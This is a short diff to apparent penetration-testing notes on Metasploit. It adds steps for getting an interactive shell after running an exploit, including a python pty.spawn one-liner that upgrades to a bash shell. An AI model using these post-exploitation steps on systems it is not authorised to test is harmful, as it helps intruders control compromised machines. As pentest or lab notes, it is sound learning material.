@@ -32,3 +32,12 @@ set lport 443
 # starting exploit
 exploit
 ````
+
+For a more intercative shell
+````
+# Enter shell
+shell
+
+# better shell
+python -c 'import pty; pty.spawn("/bin/bash")' 
+````
